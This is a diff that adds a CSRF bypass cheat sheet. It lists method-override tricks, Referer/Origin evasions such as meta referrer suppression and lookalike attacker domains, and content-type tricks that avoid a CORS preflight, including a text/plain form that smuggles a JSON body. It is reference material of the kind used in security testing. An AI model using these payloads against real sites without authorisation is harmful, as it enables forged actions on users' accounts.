@@ -1,0 +1,62 @@
+# CSRF bypasses that live in the METHOD, the REFERER/ORIGIN check, or the CONTENT-TYPE/preflight rules.
+
+# ============ METHOD BYPASSES ============
+
+# --- POST -> GET (method-conditioned CSRF validation) ---
+# Vulnerable pattern: csrf_check() returns true for any non-POST verb; endpoint reads $_REQUEST.
+# Intended:
+POST /index.php?module=Home&action=HomeAjax  (body) __csrf_token=...&widgetInfoList=[...]
+# Bypass (no token):
+GET  /index.php?module=Home&action=HomeAjax&widgetInfoList=[...]
+#   Often pairs with reflected XSS served as text/html -> one GET link triggers XSS AND skips CSRF.
+
+# --- _method / override headers (reach PUT/DELETE/PATCH via POST) ---
+# ?_method=PUT   OR body _method=DELETE   OR one of these headers:
+X-HTTP-Method
+X-HTTP-Method-Override
+X-Method-Override
+# Example:
+POST /users/delete   (body)  username=admin&_method=DELETE
+#   Laravel/Symfony/Express commonly skip CSRF on non-POST verbs assuming browsers can't issue them.
+
+# --- HEAD -> GET ---
+# Some stacks (e.g. Oak) route HEAD through the GET handler with the body suppressed.
+# If GET is limited, send HEAD to reach the GET code path.
+
+
+# ============ REFERER / ORIGIN BYPASSES ============
+
+# --- Suppress the Referer entirely (for "validate only if present" checks) ---
+# In the PoC <head>:
+<meta name="referrer" content="never">
+<meta name="referrer" content="no-referrer">
+
+# --- Substring / regex lookalikes (check does contains/startsWith/endsWith of a trusted string) ---
+http://mal.net?orig=http://example.com          # URL ENDS with trusted host
+http://example.com.mal.net                       # URL STARTS with trusted host
+Referer: example.com.attacker.com                # trusted string as a subdomain label
+# Put the trusted domain into the Referer QUERY (needs unsafe-url policy + pushState):
+#   <meta name="referrer" content="unsafe-url">
+#   history.pushState('', '', '?trusted.example.com')
+
+# --- Fail-open: strip BOTH Origin and Referer ---
+# If the app only checks when present, absence bypasses. (A correct server fails CLOSED when both absent.)
+
+
+# ============ CONTENT-TYPE / PREFLIGHT BYPASSES (JSON endpoints) ============
+
+# The 3 "simple" content-types that DON'T trigger a CORS preflight (usable from a plain HTML form):
+application/x-www-form-urlencoded
+multipart/form-data
+text/plain
+
+# Server-logic probes — the endpoint may accept JSON regardless of the declared type:
+Content-Type: text/plain
+Content-Type: text/plain; application/json      # no preflight, but server may parse as JSON
+Content-Type: application/x-www-form-urlencoded  # phone=0111...
+Content-Type: application/json                   # send anyway; some servers don't enforce the header
+Content-Type: text/xml                           # try when the endpoint is XML/SOAP
+
+# JSON body smuggled through a text/plain form input (serializes to valid JSON):
+#   <form enctype="text/plain"><input name='{"phone":"0111","a":"' value='"}'></form>
+#   -> body: {"phone":"0111","a":"="}   (see poc_templates.html #4)
